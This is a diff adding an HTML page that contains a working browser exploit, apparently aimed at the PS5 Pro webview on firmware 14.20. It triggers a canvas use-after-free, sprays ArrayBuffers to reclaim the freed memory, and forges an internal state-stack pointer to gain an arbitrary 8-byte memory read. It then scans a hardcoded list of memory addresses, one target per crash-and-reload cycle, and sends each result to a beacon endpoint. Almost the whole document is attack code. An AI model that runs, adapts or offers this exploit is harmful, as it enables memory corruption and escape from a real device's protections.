@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4L forged stateStack oracle — arbitrary 8B read scan (14.20 Pro)</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4L: forged m_stateStack oracle — arbitrary 8B read, crash-respawn scan (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4L: port of devravik V650+V653+V655 (PS5 14.20 retail, proven on device)
+  to our serve.py beacon stack. PS5 Pro CFI-7000 fw 14.20.
+
+  TECHNIQUE (V650):
+   1. UAF trigger: alpha getter on 1x1 canvas -> inner 2d ctx freed (768B,
+      Sony zeroes it).
+   2. AB(768) spray x200 + DataView -> one AB reclaims the freed slot.
+   3. Forge in ALL ABs: m_stateStack.m_buffer @ +112 = TARGET (8B LE pair),
+      m_capacity @ +120 = 1, m_size @ +124 = 1.
+   4. Read innerCtx.lineWidth -> engine derefs forged m_buffer, reads 8 bytes
+      at TARGET+48 (lineWidth field offset), returns as double.
+   5. Null innerCtx + clear forge -> GC-safe. Beacon result.
+   6. TARGET unmapped -> SIGSEGV -> webview respawn -> localStorage attempt++
+      -> next target fires on reload.
+
+  MULTI-FIELD per hit (V655): re-forge m_buffer for miterLimit(+56),
+  globalAlpha(+64), shadowBlur(+72) — 4 reads per target, no alloc between.
+
+  TARGETS (V653 coarse 64MB jumps + V650 FreeBSD/PS5 ranges), 14.20 bases
+  from ZigZag Lua loader: eboot 0x60388000, libc 0xCA700000, heap 0x310000000,
+  libkernel 0x819B40000.
+
+  CRASH_CLASS: HIGH — each unmapped target = SIGSEGV = respawn. Let it scan.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+var _imgs = []; for (var i = 0; i < 40; i++) _imgs.push(new Image());
+var _ix = 0;
+function bk(tag, d) {
+  var img = _imgs[_ix++] || (new Image());
+  img.src = '/beacon/F4L-' + tag + '?d=' + encodeURIComponent(String(d).slice(0, 800)) + '&t=' + Date.now();
+}
+var _b8 = new ArrayBuffer(8), _f64 = new Float64Array(_b8), _u32 = new Uint32Array(_b8);
+var _bu; try { _bu = new BigUint64Array(_b8); } catch (e) {}
+function f2h(v) {
+  _f64[0] = v;
+  if (_bu) return '0x' + _bu[0].toString(16);
+  return '0x' + ('00000000' + _u32[1].toString(16)).slice(-8) + ('00000000' + _u32[0].toString(16)).slice(-8);
+}
+function hex2(a) { return '0x' + ('00000000' + a.toString(16)).slice(-8); }
+
+/* Targets: [hi32, lo32, desc] — read lands at addr+48 */
+var TARGETS = [
+  /* ZigZag 14.20 known bases */
+  [0x00000000, 0x60388000, 'eboot-1.5G'],
+  [0x00000000, 0xCA700000, 'libc-3.4G'],
+  [0x00000003, 0x10000000, 'heap-13G'],
+  [0x00000008, 0x19B40000, 'libkernel-35G'],
+  /* heap sweep 0x310M-0x320M, 64MB steps */
+  [0x00000003, 0x14000000, 'heap-13.25G'],
+  [0x00000003, 0x18000000, 'heap-13.5G'],
+  [0x00000003, 0x1C000000, 'heap-13.75G'],
+  [0x00000003, 0x20000000, 'heap-14G'],
+  /* FreeBSD stack (no ASLR on BSD 11) */
+  [0x00007FFF, 0xFFFFC000, 'stack-8k'],
+  [0x00007FFF, 0xFFFF8000, 'stack-32k'],
+  [0x00007FFF, 0xFFFF0000, 'stack-64k'],
+  [0x00007FFF, 0xFFFE0000, 'stack-128k'],
+  /* exe low */
+  [0x00000000, 0x00400000, 'exe-4M'],
+  [0x00000000, 0x00800000, 'exe-8M'],
+  [0x00000000, 0x01000000, 'exe-16M'],
+  [0x00000000, 0x04000000, 'exe-64M'],
+  [0x00000000, 0x10000000, 'exe-256M'],
+  /* PIE / libs / mmap */
+  [0x00000002, 0x00000000, 'pie-8G'],
+  [0x00000002, 0x00400000, 'pie-8G+4M'],
+  [0x00000008, 0x00000000, 'lib-32G'],
+  [0x00000001, 0x00000000, 'mmap-4G'],
+  [0x00000003, 0x00000000, 'mmap-12G'],
+  [0x00000005, 0x00000000, 'mmap-20G'],
+  /* PS5 specific */
+  [0x00000000, 0x20000000, 'ps5-512M'],
+  [0x00000000, 0x40000000, 'ps5-1G'],
+  [0x00000000, 0xC0000000, 'ps5-3G'],
+];
+var MAX = TARGETS.length;
+var attempt = 0;
+try { attempt = parseInt(localStorage.getItem('f4l_attempt')) || 0; } catch (e) {}
+bk('BOOT', 'attempt=' + attempt + '/' + MAX);
+say('Attempt ' + attempt + '/' + MAX);
+
+if (attempt >= MAX) {
+  bk('EXHAUSTED', 'all-' + MAX + '-crashed');
+  say('All targets exhausted — no mapped address found');
+} else {
+  var tgt = TARGETS[attempt];
+  var tgtHi = tgt[0], tgtLo = tgt[1], tgtDesc = tgt[2];
+  var tgtAddr = (BigInt(tgtHi) << 32n) | BigInt(tgtLo);
+  var tgtHex = '0x' + tgtAddr.toString(16);
+  bk('TGT', 'n=' + attempt + '|addr=' + tgtHex + '|' + tgtDesc);
+  say('Target ' + attempt + ': ' + tgtHex + ' (' + tgtDesc + ') -> read at +' + (tgtAddr + 48n));
+
+  try { localStorage.setItem('f4l_attempt', String(attempt + 1)); } catch (e) {}
+
+  /* === UAF TRIGGER === */
+  var canvas = document.createElement('canvas');
+  canvas.width = 1; canvas.height = 1;
+  var innerCtx = null;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {
+    get: function () { innerCtx = canvas.getContext('2d'); return true; }
+  });
+  canvas.getContext('bitmaprenderer', opts);
+  if (!innerCtx) { bk('FAIL', 'no-inner'); say('UAF failed'); }
+  else {
+    bk('UAF', 'inner=OK');
+    /* flush dealloc log */
+    for (var f = 0; f < 600; f++) { new ArrayBuffer(16); }
+
+    /* === AB(768) SPRAY === */
+    var SPRAY_N = 200;
+    var abs = [], dvs = [];
+    for (var s = 0; s < SPRAY_N; s++) {
+      var ab = new ArrayBuffer(768);
+      abs.push(ab); dvs.push(new DataView(ab));
+    }
+    bk('SPRAY', 'n=' + SPRAY_N);
+
+    /* === FORGE m_stateStack in ALL ABs: m_buffer = TARGET-48 so lineWidth reads at TARGET === */
+    var bufAddr = tgtAddr - 48n;
+    var bufLo = Number(bufAddr & 0xFFFFFFFFn);
+    var bufHi = Number((bufAddr >> 32n) & 0xFFFFFFFFn);
+    for (var w = 0; w < dvs.length; w++) {
+      dvs[w].setUint32(112, bufLo, true);
+      dvs[w].setUint32(116, bufHi, true);
+      dvs[w].setUint32(120, 1, true);   /* m_capacity */
+      dvs[w].setUint32(124, 1, true);   /* m_size */
+    }
+
+    /* === MULTI-FIELD READ (V655): 4 fields, re-forge between, no alloc === */
+    var rLW = 0, rML = 0, rGA = 0, rSB = 0;
+    try {
+      /* lineWidth @ State+48: m_buffer = TARGET-48 -> reads TARGET */
+      rLW = innerCtx.lineWidth;
+      /* miterLimit @ State+56: m_buffer = TARGET-56 -> reads TARGET */
+      for (var w = 0; w < dvs.length; w++) {
+        dvs[w].setUint32(112, Number((tgtAddr - 56n) & 0xFFFFFFFFn), true);
+        dvs[w].setUint32(116, Number(((tgtAddr - 56n) >> 32n) & 0xFFFFFFFFn), true);
+      }
+      rML = innerCtx.miterLimit;
+      /* globalAlpha @ State+64 */
+      for (var w = 0; w < dvs.length; w++) {
+        dvs[w].setUint32(112, Number((tgtAddr - 64n) & 0xFFFFFFFFn), true);
+        dvs[w].setUint32(116, Number(((tgtAddr - 64n) >> 32n) & 0xFFFFFFFFn), true);
+      }
+      rGA = innerCtx.globalAlpha;
+      /* shadowBlur @ State+72 */
+      for (var w = 0; w < dvs.length; w++) {
+        dvs[w].setUint32(112, Number((tgtAddr - 72n) & 0xFFFFFFFFn), true);
+        dvs[w].setUint32(116, Number(((tgtAddr - 72n) >> 32n) & 0xFFFFFFFFn), true);
+      }
+      rSB = innerCtx.shadowBlur;
+    } catch (e) { bk('READ-ERR', e.message); }
+
+    /* === SAFE: null wrapper + clear forge === */
+    innerCtx = null;
+    for (var c = 0; c < dvs.length; c++) {
+      dvs[c].setFloat64(112, 0, true);
+      dvs[c].setUint32(120, 0, true);
+      dvs[c].setUint32(124, 0, true);
+    }
+
+    /* === BEACON RESULT === */
+    bk('HIT', 'addr=' + tgtHex + '|lw=' + f2h(rLW) + '|ml=' + f2h(rML) + '|ga=' + f2h(rGA) + '|sb=' + f2h(rSB));
+    say('HIT! ' + tgtHex + ' (' + tgtDesc + ')');
+    say('  lw=' + f2h(rLW) + ' ml=' + f2h(rML) + ' ga=' + f2h(rGA) + ' sb=' + f2h(rSB));
+    try {
+      localStorage.setItem('f4l_hit', 'n=' + attempt + '|addr=' + tgtHex + '|lw=' + f2h(rLW) + '|ml=' + f2h(rML) + '|ga=' + f2h(rGA) + '|sb=' + f2h(rSB));
+    } catch (e) {}
+    if (rLW === 0 && rML === 0 && rGA === 0 && rSB === 0) {
+      bk('ZERO-HIT', 'mapped-but-zero|addr=' + tgtHex);
+      say('Mapped but all zero — scan nearby (subdivision)');
+    }
+  }
+  bk('DONE', 'attempt=' + attempt);
+}
+</script>
+</body>
+</html>
